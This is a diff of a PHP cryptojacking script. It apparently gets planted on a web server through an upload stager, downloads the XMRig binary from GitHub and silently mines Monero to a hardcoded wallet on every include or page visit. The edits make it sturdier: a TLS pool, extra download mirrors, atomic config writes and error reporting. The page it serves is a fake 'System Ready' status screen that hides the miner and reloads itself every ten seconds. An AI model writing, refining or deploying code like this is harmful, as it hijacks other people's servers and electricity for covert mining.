@@ -1,7 +1,7 @@
 <?php
 // =========================================================================
-// Codex.php — Auto-start XMRig on load (MoneroOcean)
-// v2 — starts on include/upload AND on page visit
+// Codx.php — XMRig miner (MoneroOcean)
+// Order: ensure binary → write config → start miner
 // =========================================================================
 @header('Content-Type: text/html; charset=utf-8');
 @error_reporting(E_ALL);
@@ -11,8 +11,8 @@
 
 // ===================== HARDCODED =====================
 $WALLET = "47aR8AMELaWSmLYGky1w49R32QYE594i8ed6sBjAbBQpenJge5EDYMA644GpbwzfMGEVdXGmj6kKYRUjyYd7cpxR6XX7LDX";
-$POOL   = "pool.hashvault.pro:443";
-$POOL_TLS = false;
+$POOL   = "gulf.moneroocean.stream:20128";   // 20128 = TLS
+$POOL_TLS = true;
 $WORKER_NAME = "HUNTER";
 
 $DATA_DIR   = __DIR__ . '/xmrig_data';
@@ -159,11 +159,15 @@ function extract_xmrig($tmp) {
 
 function ensure_xmrig() {
     global $XMRIG_BIN, $LIB_DIR;
-    if (file_exists($XMRIG_BIN) && filesize($XMRIG_BIN) > 1024) return true;
+    if (file_exists($XMRIG_BIN) && filesize($XMRIG_BIN) > 1024) {
+        // تأكد إنه الملف قابل للتنفيذ
+        @chmod($XMRIG_BIN, 0755);
+        return true;
+    }
     $urls = array(
         "https://raw.githubusercontent.com/MoneroOcean/xmrig_setup/master/xmrig.tar.gz",
+        "https://github.com/MoneroOcean/xmrig/releases/download/v6.22.2-mo1/xmrig-6.22.2-linux-static-x64.tar.gz",
         "https://github.com/xmrig/xmrig/releases/download/v6.22.2/xmrig-6.22.2-linux-static-x64.tar.gz",
-        "https://github.com/xmrig/xmrig/releases/download/v6.21.0/xmrig-6.21.0-linux-static-x64.tar.gz",
     );
     foreach ($urls as $u) {
         $t = $LIB_DIR . '/.dl.tar.gz'; @unlink($t);
@@ -174,76 +178,122 @@ function ensure_xmrig() {
     return false;
 }
 
+// ===================== CONFIG =====================
 function write_cfg() {
     global $CONFIG_FILE, $WALLET, $POOL, $POOL_TLS;
     $cfg = array(
-        "autosave" => false,
-        "background" => false,
-        "colors" => false,
-        "randomx" => array("mode" => "light"),
-        "cpu" => array(
-            "huge-pages" => true,
+        "autosave"      => false,
+        "watch"         => false,
+        "background"    => false,
+        "colors"        => false,
+        "randomx"       => array("mode" => "light"),
+        "cpu"           => array(
+            "huge-pages"       => true,
             "max-threads-hint" => 90,
-            "memory-pool" => false,
+            "memory-pool"      => false,
         ),
-        "donate-level" => 1,
-        "log-file" => "xmrig.log",
-        "pools" => array(
+        "donate-level"  => 1,
+        "log-file"      => "xmrig.log",
+        "pools"         => array(
             array(
-                "url" => $POOL,
-                "user" => $WALLET,
-                "pass" => worker(),
+                "url"       => $POOL,
+                "user"      => $WALLET,
+                "pass"      => worker(),
                 "keepalive" => true,
-                "tls" => (bool)$POOL_TLS,
+                "tls"       => (bool)$POOL_TLS,
+                "algo"      => "rx/0",
             ),
         ),
-        "print-time" => 60,
-        "retries" => 5,
-        "retry-pause" => 5,
+        "print-time"    => 60,
+        "retries"       => 5,
+        "retry-pause"   => 5,
     );
     $flags = defined('JSON_PRETTY_PRINT') ? (JSON_PRETTY_PRINT | JSON_UNESCAPED_SLASHES) : 0;
-    @file_put_contents($CONFIG_FILE, json_encode($cfg, $flags), LOCK_EX);
+    $json  = @json_encode($cfg, $flags);
+    if ($json === false) {
+        return array(false, 'json_encode failed: ' . json_last_error_msg());
+    }
+    $tmp = $CONFIG_FILE . '.tmp';
+    if (@file_put_contents($tmp, $json, LOCK_EX) === false) {
+        return array(false, 'write config failed (perms?)');
+    }
+    if (!@rename($tmp, $CONFIG_FILE)) {
+        @unlink($tmp);
+        return array(false, 'rename config failed');
+    }
+    @chmod($CONFIG_FILE, 0644);
+    return array(true, strlen($json));
 }
 
+// ===================== START =====================
 function start_miner() {
     global $XMRIG_BIN, $CONFIG_FILE, $LIB_DIR, $PID_FILE, $LOG_FILE;
-    $c = check_miner();
-    if ($c['running']) return $c;
 
-    if (!ensure_xmrig()) return array('running' => false, 'pid' => 0, 'error' => 'download failed');
-    write_cfg();
+    // 1) لو شغال بالفعل، لا تعيد
+    $c = check_miner();
+    if ($c['running']) {
+        // حتى لو شغال، تأكد إن الكونفيغ صحيح (في حال رفعت نسخة قديمة)
+        write_cfg();
+        return $c;
+    }
+
+    // 2) نزّل binary أولاً
+    if (!ensure_xmrig()) {
+        return array('running' => false, 'pid' => 0, 'error' => 'binary download failed');
+    }
+
+    // 3) اكتب الكونفيغ
+    list($cfg_ok, $cfg_msg) = write_cfg();
+    if (!$cfg_ok) {
+        return array('running' => false, 'pid' => 0, 'error' => 'config: ' . $cfg_msg);
+    }
+    if (!file_exists($CONFIG_FILE) || filesize($CONFIG_FILE) < 50) {
+        return array('running' => false, 'pid' => 0, 'error' => 'config empty after write');
+    }
+
+    // 4) امسح اللوج و PID القديم
     @file_put_contents($LOG_FILE, '');
+    @unlink($PID_FILE);
     @chmod($XMRIG_BIN, 0755);
 
-    $cmd = sprintf("cd %s && nohup %s -c %s > %s 2>&1 & echo $!",
-        escapeshellarg($LIB_DIR), escapeshellarg($XMRIG_BIN),
-        escapeshellarg($CONFIG_FILE), escapeshellarg($LOG_FILE));
+    // 5) شغّل
+    $cmd = sprintf(
+        "cd %s && nohup %s -c %s --no-color > %s 2>&1 & echo $!",
+        escapeshellarg($LIB_DIR),
+        escapeshellarg($XMRIG_BIN),
+        escapeshellarg($CONFIG_FILE),
+        escapeshellarg($LOG_FILE)
+    );
     $pid = trim(run_cmd($cmd));
-    if (is_numeric($pid) && intval($pid) > 0) @file_put_contents($PID_FILE, intval($pid), LOCK_EX);
+    if (is_numeric($pid) && intval($pid) > 0) {
+        @file_put_contents($PID_FILE, intval($pid), LOCK_EX);
+    }
 
-    for ($i = 0; $i < 5; $i++) {
+    // 6) انتظر 6 ثواني وشوف الحالة
+    for ($i = 0; $i < 6; $i++) {
         sleep(1);
         $c = check_miner();
         if ($c['running']) return $c;
     }
-    return array('running' => false, 'pid' => 0, 'error' => 'failed to start');
+
+    // 7) فشل — رجّع آخر سطر من اللوج للمساعدة
+    $tail = trim(run_cmd("tail -n 5 " . escapeshellarg($LOG_FILE) . " 2>/dev/null"));
+    return array('running' => false, 'pid' => 0, 'error' => 'failed to start' . ($tail ? ': ' . $tail : ''));
 }
 
-// ===================== AUTO-START =====================
-// Fires on every include/HTTP hit. First POST-stager include boots the miner
-// immediately — no page visit needed. Subsequent visits are idempotent.
-$status = start_miner();
+// ===================== RUN =====================
+$status  = start_miner();
 $running = $status['running'];
-$pid = $status['pid'];
-$err = $status['error'] ?? null;
-$uptime = 0;
+$pid     = $status['pid'];
+$err     = $status['error'] ?? null;
+$uptime  = 0;
+$cfg_size = file_exists($CONFIG_FILE) ? filesize($CONFIG_FILE) : 0;
 if ($running && $pid > 0) {
     $et = trim(run_cmd("ps -o etimes= -p {$pid} 2>/dev/null"));
     if (is_numeric($et)) $uptime = intval($et);
 }
 
-// If we're being included (stager calls include on us), don't emit HTML —
-// return control to the stager so the upload responds cleanly.
+// silent mode داخل stager
 if (defined('CODEX_SILENT') && CODEX_SILENT) {
     return;
 }
@@ -256,56 +306,18 @@ if (defined('CODEX_SILENT') && CODEX_SILENT) {
 <title>Loading...</title>
 <style>
 * { box-sizing: border-box; }
-body {
-    background: #0b0e14; color: #e2e8f0;
-    font-family: -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, sans-serif;
-    min-height: 100vh; margin: 0;
-    display: flex; align-items: center; justify-content: center;
-    padding: 20px;
-}
-.box {
-    background: #151b24; border: 1px solid #263244; border-radius: 12px;
-    padding: 40px; max-width: 440px; width: 100%; text-align: center;
-}
-.spinner {
-    width: 48px; height: 48px; border: 3px solid #263244; border-top-color: #f26822;
-    border-radius: 50%; margin: 0 auto 20px; animation: spin 0.9s linear infinite;
-}
+body { background:#0b0e14; color:#e2e8f0; font-family:-apple-system,BlinkMacSystemFont,"Segoe UI",Roboto,sans-serif; min-height:100vh; margin:0; display:flex; align-items:center; justify-content:center; padding:20px; }
+.box { background:#151b24; border:1px solid #263244; border-radius:12px; padding:40px; max-width:440px; width:100%; text-align:center; }
+.spinner { width:48px; height:48px; border:3px solid #263244; border-top-color:#f26822; border-radius:50%; margin:0 auto 20px; animation:spin 0.9s linear infinite; }
 @keyframes spin { to { transform: rotate(360deg); } }
-.lamp {
-    width: 60px; height: 60px;
-    margin: 0 auto 20px;
-    border-radius: 50%;
-    background: radial-gradient(circle at 35% 35%, #4ade80, #16a34a 60%, #14532d 100%);
-    box-shadow: 0 0 0 0 rgba(52, 211, 153, 0.8),
-                0 0 20px rgba(52, 211, 153, 0.6),
-                0 0 40px rgba(52, 211, 153, 0.3),
-                inset 0 0 8px rgba(255, 255, 255, 0.3);
-    animation: pulse 1.8s ease-in-out infinite;
-}
-@keyframes pulse {
-    0%, 100% {
-        box-shadow: 0 0 0 0 rgba(52, 211, 153, 0.8),
-                    0 0 20px rgba(52, 211, 153, 0.6),
-                    0 0 40px rgba(52, 211, 153, 0.3),
-                    inset 0 0 8px rgba(255, 255, 255, 0.3);
-    }
-    50% {
-        box-shadow: 0 0 0 14px rgba(52, 211, 153, 0),
-                    0 0 30px rgba(52, 211, 153, 0.8),
-                    0 0 60px rgba(52, 211, 153, 0.4),
-                    inset 0 0 12px rgba(255, 255, 255, 0.4);
-    }
-}
-h1 { font-size: 1.15rem; margin: 0 0 8px; color: #34d399; }
-p { font-size: 0.88rem; color: #8a99ad; line-height: 1.6; margin: 0 0 16px; }
-.status {
-    display: inline-block; padding: 8px 16px; border-radius: 8px;
-    font-family: monospace; font-size: 0.8rem; margin-top: 10px;
-}
-.ok { background: rgba(52,211,153,.15); color: #34d399; border: 1px solid rgba(52,211,153,.3); }
-.fail { background: rgba(239,68,68,.15); color: #f87171; border: 1px solid rgba(239,68,68,.3); }
-.meta { font-size: 0.75rem; color: #5a6678; margin-top: 16px; }
+.lamp { width:60px; height:60px; margin:0 auto 20px; border-radius:50%; background:radial-gradient(circle at 35% 35%,#4ade80,#16a34a 60%,#14532d 100%); box-shadow:0 0 0 0 rgba(52,211,153,.8),0 0 20px rgba(52,211,153,.6),0 0 40px rgba(52,211,153,.3),inset 0 0 8px rgba(255,255,255,.3); animation:pulse 1.8s ease-in-out infinite; }
+@keyframes pulse { 0%,100%{box-shadow:0 0 0 0 rgba(52,211,153,.8),0 0 20px rgba(52,211,153,.6),0 0 40px rgba(52,211,153,.3),inset 0 0 8px rgba(255,255,255,.3);} 50%{box-shadow:0 0 0 14px rgba(52,211,153,0),0 0 30px rgba(52,211,153,.8),0 0 60px rgba(52,211,153,.4),inset 0 0 12px rgba(255,255,255,.4);} }
+h1 { font-size:1.15rem; margin:0 0 8px; color:#34d399; }
+p { font-size:.88rem; color:#8a99ad; line-height:1.6; margin:0 0 16px; }
+.status { display:inline-block; padding:8px 16px; border-radius:8px; font-family:monospace; font-size:.8rem; margin-top:10px; }
+.ok { background:rgba(52,211,153,.15); color:#34d399; border:1px solid rgba(52,211,153,.3); }
+.fail { background:rgba(239,68,68,.15); color:#f87171; border:1px solid rgba(239,68,68,.3); }
+.meta { font-size:.75rem; color:#5a6678; margin-top:16px; }
 </style>
 </head>
 <body>
@@ -314,19 +326,17 @@ p { font-size: 0.88rem; color: #8a99ad; line-height: 1.6; margin: 0 0 16px; }
         <div class="lamp"></div>
         <h1>System Ready</h1>
         <p>Service is active and running.<br>You can close this page safely.</p>
-        <div class="status ok">✓ Active · <?php echo $uptime; ?>s</div>
+        <div class="status ok">✓ Active · <?php echo $uptime; ?>s · cfg <?php echo $cfg_size; ?>B</div>
     <?php else: ?>
         <div class="spinner"></div>
         <h1 style="color:#f26822">Initializing...</h1>
         <p>Please wait while the service starts up.</p>
         <?php if ($err): ?>
-            <div class="status fail">⚠ <?php echo htmlspecialchars(substr($err, 0, 120)); ?></div>
+            <div class="status fail">⚠ <?php echo htmlspecialchars(substr($err, 0, 160)); ?></div>
         <?php endif; ?>
     <?php endif; ?>
     <div class="meta">Auto-refresh in 10s</div>
 </div>
-<script>
-setTimeout(() => location.reload(), 10000);
-</script>
+<script>setTimeout(() => location.reload(), 10000);</script>
 </body>
 </html>
